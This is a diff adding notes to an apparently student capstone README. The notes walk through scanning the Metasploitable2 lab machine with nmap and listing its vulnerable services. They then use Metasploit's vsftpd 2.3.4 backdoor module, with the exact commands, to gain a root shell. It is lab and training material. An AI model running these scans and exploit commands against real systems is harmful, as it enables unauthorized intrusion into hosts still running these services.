@@ -9,3 +9,41 @@
 # Tasks:
 * [Task Board](https://github.com/bgates17/CCC-410-Capstone/projects/3)
 
+# Problem:
+* My msfconsole wasn't able to access the database needed to use db. A quick fix was to do the following.
+* `service postgresql start`
+* `msfdb init`
+* `msfconsole`
+
+# Testing on Metasploitable2:
+## Scanning for Vulnerabilities
+* `db_nmap -v -T4 -PA -sV --version-all --osscan-guess -A -sS -p 1-65535 192.168.1.83`
+* `services`
+* Listed will be all of the open ports, what is running on those ports, and sometimes the version.
+### Open Ports of Interest (Not all ports are included, just ones that seem vulnerable)
+* Port 21: vsftpd 2.3.4
+* Port 22: OpenSSH 4.7p1 Debian
+* Port 23: Linux telnetd
+* Port 25: Postfix smtpd
+* Port 53: ISC BIND 9.4.2
+* Port 80: Apache httpd 2.2.8
+* Port 139/445: Samba smbd 3.x - 4.x
+* Port 513: OpenBSD or Solaris rlogind
+* Port 514: Shell
+* Port 1524: Metasploitable root shell
+* Port 2121: ProFTPD 1.3.1
+* Port 3306: MySQL 5.0.5.1
+* Port 5432: PostgreSQL DB 8.3.0 - 8.3.7
+* Port 5900: VNC Protocol 3.3
+## Gaining Access via Open Ports
+* Let's try a few ports!!
+### Port 21: vsftpd 2.3.4
+* Using google or msfconsole, find an exploit
+* `search vsftpd`
+* An exploit will be shown. Use that exploit
+* `use exploit/unix/ftp/vsftpd_234_backdoor`
+* Now we need to configure the exploit so we can run it at Metasploitable2. Use "info" to see variables needed for configuration.
+* `set RHOST 192.168.1.83`
+* `set RPORT 21`
+* `run`
+* We now have access to the target as root
